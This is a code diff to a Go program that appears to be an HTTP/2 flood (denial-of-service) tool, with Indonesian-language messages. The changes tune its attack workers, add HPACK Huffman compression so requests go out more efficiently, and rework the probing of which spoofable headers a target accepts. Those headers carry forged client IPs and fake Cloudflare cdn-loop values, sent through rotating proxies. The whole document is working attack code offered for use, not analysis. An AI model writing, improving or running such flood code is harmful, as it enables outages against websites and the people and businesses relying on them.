@@ -37,11 +37,15 @@ const (
 )
 
 const (
-	Workers     = 1500
+	Workers     = 500
 	BatchSize   = 20
 	MaxStreamID = 1<<31 - 1
 	DialTimeout = 2 * time.Second
 	MaxRetries  = 2
+
+	MaxPendingQueue = BatchSize * 3
+	MaxLogSeenKeys  = 1024
+	DrainBufSize    = 16384
 )
 
 var (
@@ -62,9 +66,26 @@ func logOnce(key, format string, args ...interface{}) {
 		logMu.Unlock()
 		return
 	}
-	logSeenOnce[key] = true
+	if len(logSeenOnce) < MaxLogSeenKeys {
+		logSeenOnce[key] = true
+	}
 	logMu.Unlock()
 	fmt.Fprintf(os.Stderr, format+"\n", args...)
+}
+
+var (
+	globalRandMu sync.Mutex
+	globalRand   = rand.New(rand.NewSource(time.Now().UnixNano()))
+)
+
+func globalIntn(n int) int {
+	if n <= 0 {
+		return 0
+	}
+	globalRandMu.Lock()
+	v := globalRand.Intn(n)
+	globalRandMu.Unlock()
+	return v
 }
 
 var h2ErrNames = map[uint32]string{
@@ -155,10 +176,19 @@ type headerItem struct {
 	name, value string
 }
 
+type supportedHeaders struct {
+	OriginalURL   bool
+	ForwardedHost bool
+	RequestID     bool
+	CDNLoop       bool
+	CFConnecting  bool
+	TrueClientIP  bool
+}
+
 type probeConfig struct {
 	MaxPath        int
 	MaxHeader      int
-	Supported      map[string]bool
+	Supported      supportedHeaders
 	HTTPVersion    string
 	ValidOrigins   []string
 	ValidUAs       []string
@@ -229,6 +259,100 @@ func RST(rng *rand.Rand, length int) string {
 
 func fakeIP(rng *rand.Rand) string {
 	return fmt.Sprintf("%d.%d.%d.%d", rng.Intn(256), rng.Intn(256), rng.Intn(256), rng.Intn(256))
+}
+
+type huffCode struct {
+	code uint32
+	bits uint8
+}
+
+var huffmanTable = [257]huffCode{
+	{0x1ff8, 13}, {0x7fffd8, 23}, {0xfffffe2, 28}, {0xfffffe3, 28},
+	{0xfffffe4, 28}, {0xfffffe5, 28}, {0xfffffe6, 28}, {0xfffffe7, 28},
+	{0xfffffe8, 28}, {0xffffea, 24}, {0x3ffffffc, 30}, {0xfffffe9, 28},
+	{0xfffffea, 28}, {0x3ffffffd, 30}, {0xfffffeb, 28}, {0xfffffec, 28},
+	{0xfffffed, 28}, {0xfffffee, 28}, {0xfffffef, 28}, {0xffffff0, 28},
+	{0xffffff1, 28}, {0xffffff2, 28}, {0x3ffffffe, 30}, {0xffffff3, 28},
+	{0xffffff4, 28}, {0xffffff5, 28}, {0xffffff6, 28}, {0xffffff7, 28},
+	{0xffffff8, 28}, {0xffffff9, 28}, {0xffffffa, 28}, {0xffffffb, 28},
+	{0x14, 6}, {0x3f8, 10}, {0x3f9, 10}, {0xffa, 12},
+	{0x1ff9, 13}, {0x15, 6}, {0xf8, 8}, {0x7fa, 11},
+	{0x3fa, 10}, {0x3fb, 10}, {0xf9, 8}, {0x7fb, 11},
+	{0xfa, 8}, {0x16, 6}, {0x17, 6}, {0x18, 6},
+	{0x0, 5}, {0x1, 5}, {0x2, 5}, {0x19, 6},
+	{0x1a, 6}, {0x1b, 6}, {0x1c, 6}, {0x1d, 6},
+	{0x1e, 6}, {0x1f, 6}, {0x5c, 7}, {0xfb, 8},
+	{0x7ffc, 15}, {0x20, 6}, {0xffb, 12}, {0x3fc, 10},
+	{0x1ffa, 13}, {0x21, 6}, {0x5d, 7}, {0x5e, 7},
+	{0x5f, 7}, {0x60, 7}, {0x61, 7}, {0x62, 7},
+	{0x63, 7}, {0x64, 7}, {0x65, 7}, {0x66, 7},
+	{0x67, 7}, {0x68, 7}, {0x69, 7}, {0x6a, 7},
+	{0x6b, 7}, {0x6c, 7}, {0x6d, 7}, {0x6e, 7},
+	{0x6f, 7}, {0x70, 7}, {0x71, 7}, {0x72, 7},
+	{0xfc, 8}, {0x73, 7}, {0xfd, 8}, {0x1ffb, 13},
+	{0x7fff0, 19}, {0x1ffc, 13}, {0x3ffc, 14}, {0x22, 6},
+	{0x7ffd, 15}, {0x3, 5}, {0x23, 6}, {0x4, 5},
+	{0x24, 6}, {0x5, 5}, {0x25, 6}, {0x26, 6},
+	{0x27, 6}, {0x6, 5}, {0x74, 7}, {0x75, 7},
+	{0x28, 6}, {0x29, 6}, {0x2a, 6}, {0x7, 5},
+	{0x2b, 6}, {0x76, 7}, {0x2c, 6}, {0x8, 5},
+	{0x9, 5}, {0x2d, 6}, {0x77, 7}, {0x78, 7},
+	{0x79, 7}, {0x7a, 7}, {0x7b, 7}, {0x7ffe, 15},
+	{0x7fc, 11}, {0x3ffd, 14}, {0x1ffd, 13}, {0xffffffc, 28},
+	{0xfffe6, 20}, {0x3fffd2, 22}, {0xfffe7, 20}, {0xfffe8, 20},
+	{0x3fffd3, 22}, {0x3fffd4, 22}, {0x3fffd5, 22}, {0x7fffd9, 23},
+	{0x3fffd6, 22}, {0x7fffda, 23}, {0x7fffdb, 23}, {0x7fffdc, 23},
+	{0x7fffdd, 23}, {0x7fffde, 23}, {0xffffeb, 24}, {0x7fffdf, 23},
+	{0xffffec, 24}, {0xffffed, 24}, {0x3fffd7, 22}, {0x7fffe0, 23},
+	{0xffffee, 24}, {0x7fffe1, 23}, {0x7fffe2, 23}, {0x7fffe3, 23},
+	{0x7fffe4, 23}, {0x1fffdc, 21}, {0x3fffd8, 22}, {0x7fffe5, 23},
+	{0x3fffd9, 22}, {0x7fffe6, 23}, {0x7fffe7, 23}, {0xffffef, 24},
+	{0x3fffda, 22}, {0x1fffdd, 21}, {0xfffe9, 20}, {0x3fffdb, 22},
+	{0x3fffdc, 22}, {0x7fffe8, 23}, {0x7fffe9, 23}, {0x1fffde, 21},
+	{0x7fffea, 23}, {0x3fffdd, 22}, {0x3fffde, 22}, {0xfffff0, 24},
+	{0x1fffdf, 21}, {0x3fffdf, 22}, {0x7fffeb, 23}, {0x7fffec, 23},
+	{0x1fffe0, 21}, {0x1fffe1, 21}, {0x3fffe0, 22}, {0x1fffe2, 21},
+	{0x7fffed, 23}, {0x3fffe1, 22}, {0x7fffee, 23}, {0x7fffef, 23},
+	{0xfffea, 20}, {0x3fffe2, 22}, {0x3fffe3, 22}, {0x3fffe4, 22},
+	{0x7ffff0, 23}, {0x3fffe5, 22}, {0x3fffe6, 22}, {0x7ffff1, 23},
+	{0x3ffffe0, 26}, {0x3ffffe1, 26}, {0xfffeb, 20}, {0x7fff1, 19},
+	{0x3fffe7, 22}, {0x7ffff2, 23}, {0x3fffe8, 22}, {0x1ffffec, 25},
+	{0x3ffffe2, 26}, {0x3ffffe3, 26}, {0x3ffffe4, 26}, {0x7ffffde, 27},
+	{0x7ffffdf, 27}, {0x3ffffe5, 26}, {0xfffff1, 24}, {0x1ffffed, 25},
+	{0x7fff2, 19}, {0x1fffe3, 21}, {0x3ffffe6, 26}, {0x7ffffe0, 27},
+	{0x7ffffe1, 27}, {0x3ffffe7, 26}, {0x7ffffe2, 27}, {0xfffff2, 24},
+	{0x1fffe4, 21}, {0x1fffe5, 21}, {0x3ffffe8, 26}, {0x3ffffe9, 26},
+	{0xffffffd, 28}, {0x7ffffe3, 27}, {0x7ffffe4, 27}, {0x7ffffe5, 27},
+	{0xfffec, 20}, {0xfffff3, 24}, {0xfffed, 20}, {0x1fffe6, 21},
+	{0x3fffe9, 22}, {0x1fffe7, 21}, {0x1fffe8, 21}, {0x7ffff3, 23},
+	{0x3fffea, 22}, {0x3fffeb, 22}, {0x1ffffee, 25}, {0x1ffffef, 25},
+	{0xfffff4, 24}, {0xfffff5, 24}, {0x3ffffea, 26}, {0x7ffff4, 23},
+	{0x3ffffeb, 26}, {0x7ffffe6, 27}, {0x3ffffec, 26}, {0x3ffffed, 26},
+	{0x7ffffe7, 27}, {0x7ffffe8, 27}, {0x7ffffe9, 27}, {0x7ffffea, 27},
+	{0x7ffffeb, 27}, {0xffffffe, 28}, {0x7ffffec, 27}, {0x7ffffed, 27},
+	{0x7ffffee, 27}, {0x7ffffef, 27}, {0x7fffff0, 27}, {0x3ffffee, 26},
+	{0x3fffffff, 30},
+}
+
+func huffmanEncode(s string) []byte {
+	var out []byte
+	var bits uint64
+	var nbits uint
+	for i := 0; i < len(s); i++ {
+		h := huffmanTable[s[i]]
+		bits = (bits << h.bits) | uint64(h.code)
+		nbits += uint(h.bits)
+		for nbits >= 8 {
+			nbits -= 8
+			out = append(out, byte(bits>>nbits))
+		}
+	}
+	if nbits > 0 {
+		pad := 8 - nbits
+		bits = (bits << pad) | ((uint64(1) << pad) - 1)
+		out = append(out, byte(bits))
+	}
+	return out
 }
 
 type HpackEncoder struct {
@@ -316,6 +440,18 @@ func encodeVarInt(v int, buf *bytes.Buffer) {
 }
 
 func (e *HpackEncoder) encodeString(s string, buf *bytes.Buffer) {
+	huff := huffmanEncode(s)
+	if len(huff) < len(s) {
+		length := len(huff)
+		if length < 127 {
+			buf.WriteByte(0x80 | byte(length))
+		} else {
+			buf.WriteByte(0xFF)
+			encodeVarInt(length-127, buf)
+		}
+		buf.Write(huff)
+		return
+	}
 	length := len(s)
 	if length < 127 {
 		buf.WriteByte(byte(length))
@@ -777,7 +913,7 @@ func dialTLSWithRetry(ctx context.Context, host string, alpn []string, maxAttemp
 			if ctx.Err() != nil {
 				break
 			}
-			p := proxyPool[rand.Intn(len(proxyPool))]
+			p := proxyPool[globalIntn(len(proxyPool))]
 			c, err := dialTLS(ctx, host, alpn, p)
 			if err == nil {
 				return c, nil
@@ -936,7 +1072,7 @@ func PMH(host, path string) int {
 	return berhasil
 }
 
-func PHR(host, path string) map[string]bool {
+func PHR(host, path string) supportedHeaders {
 	pc := &probeConn{host: host}
 	defer pc.close()
 	names := []string{
@@ -949,7 +1085,7 @@ func PHR(host, path string) map[string]bool {
 	}
 	rng := rand.New(rand.NewSource(time.Now().UnixNano()))
 	fake := fmt.Sprintf("%d.%d.%d.%d", rng.Intn(256), rng.Intn(256), rng.Intn(256), rng.Intn(256))
-	result := make(map[string]bool)
+	var result supportedHeaders
 	for _, h := range names {
 		var v string
 		switch h {
@@ -968,11 +1104,21 @@ func PHR(host, path string) map[string]bool {
 			{"user-agent", "Mozilla/5.0"},
 			{h, v},
 		})
-		if err != nil {
-			result[h] = false
-			continue
+		ok := err == nil && http1Status(st)
+		switch h {
+		case "x-original-url":
+			result.OriginalURL = ok
+		case "x-forwarded-host":
+			result.ForwardedHost = ok
+		case "x-request-id":
+			result.RequestID = ok
+		case "cdn-loop":
+			result.CDNLoop = ok
+		case "cf-connecting-ip":
+			result.CFConnecting = ok
+		case "true-client-ip":
+			result.TrueClientIP = ok
 		}
-		result[h] = http1Status(st)
 	}
 	return result
 }
@@ -1267,7 +1413,7 @@ func (c *H2Conn) signalStreamDone() {
 
 func (c *H2Conn) drain(ctx context.Context) {
 	hdr := make([]byte, 9)
-	buf := make([]byte, 65536)
+	buf := make([]byte, DrainBufSize)
 
 	for ctx.Err() == nil && !c.isClosed() {
 		c.tlsConn.SetReadDeadline(time.Now().Add(30 * time.Second))
@@ -1589,25 +1735,23 @@ func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig,
 		h = append(h, headerItem{"access-control-request-method", "GET"})
 	}
 
-	if cfg.Supported != nil {
-		if cfg.Supported["x-original-url"] && rng.Intn(3) == 0 {
-			h = append(h, headerItem{"x-original-url", "/" + RST(rng, 8)})
-		}
-		if cfg.Supported["x-forwarded-host"] && rng.Intn(3) == 0 {
-			h = append(h, headerItem{"x-forwarded-host", host})
-		}
-		if cfg.Supported["x-request-id"] && rng.Intn(3) == 0 {
-			h = append(h, headerItem{"x-request-id", strconv.FormatInt(rng.Int63(), 16)})
-		}
-		if cfg.Supported["cdn-loop"] && rng.Intn(4) == 0 {
-			h = append(h, headerItem{"cdn-loop", "cloudflare"})
-		}
-		if cfg.Supported["cf-connecting-ip"] && rng.Intn(4) == 0 {
-			h = append(h, headerItem{"cf-connecting-ip", fakeIP(rng)})
-		}
-		if cfg.Supported["true-client-ip"] && rng.Intn(4) == 0 {
-			h = append(h, headerItem{"true-client-ip", fakeIP(rng)})
-		}
+	if cfg.Supported.OriginalURL && rng.Intn(3) == 0 {
+		h = append(h, headerItem{"x-original-url", "/" + RST(rng, 8)})
+	}
+	if cfg.Supported.ForwardedHost && rng.Intn(3) == 0 {
+		h = append(h, headerItem{"x-forwarded-host", host})
+	}
+	if cfg.Supported.RequestID && rng.Intn(3) == 0 {
+		h = append(h, headerItem{"x-request-id", strconv.FormatInt(rng.Int63(), 16)})
+	}
+	if cfg.Supported.CDNLoop && rng.Intn(4) == 0 {
+		h = append(h, headerItem{"cdn-loop", "cloudflare"})
+	}
+	if cfg.Supported.CFConnecting && rng.Intn(4) == 0 {
+		h = append(h, headerItem{"cf-connecting-ip", fakeIP(rng)})
+	}
+	if cfg.Supported.TrueClientIP && rng.Intn(4) == 0 {
+		h = append(h, headerItem{"true-client-ip", fakeIP(rng)})
 	}
 
 	if rng.Intn(3) == 0 {
@@ -1657,6 +1801,13 @@ func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig,
 type pendingReq struct {
 	headers []headerItem
 	tries   int
+}
+
+func trimPending(pending []pendingReq) []pendingReq {
+	if len(pending) > MaxPendingQueue {
+		return pending[:MaxPendingQueue]
+	}
+	return pending
 }
 
 func attackWorker(ctx context.Context, host, path, cookie string, cfg probeConfig, wg *sync.WaitGroup) {
@@ -1734,9 +1885,7 @@ func attackWorker(ctx context.Context, host, path, cookie string, cfg probeConfi
 						pending = append(pending, p)
 					}
 				}
-				if len(pending) > BatchSize*3 {
-					pending = pending[:BatchSize*3]
-				}
+				pending = trimPending(pending)
 				break
 			}
 
@@ -1761,9 +1910,7 @@ func attackWorker(ctx context.Context, host, path, cookie string, cfg probeConfi
 						pending = append(pending, p)
 					}
 				}
-				if len(pending) > BatchSize*3 {
-					pending = pending[:BatchSize*3]
-				}
+				pending = trimPending(pending)
 				break
 			}
 
@@ -1776,9 +1923,7 @@ func attackWorker(ctx context.Context, host, path, cookie string, cfg probeConfi
 					pending = append(pending, p)
 				}
 			}
-			if len(pending) > BatchSize*3 {
-				pending = pending[:BatchSize*3]
-			}
+			pending = trimPending(pending)
 		}
 
 		disarm()
@@ -1958,7 +2103,7 @@ func main() {
 	if len(args) >= 2 {
 		if d, err := strconv.Atoi(args[1]); err == nil && d > 0 {
 			if d > 660 {
-				fmt.Println("Durasi maksimal 180s")
+				fmt.Println("Durasi maksimal 660s")
 				dur = 660
 			} else {
 				dur = d
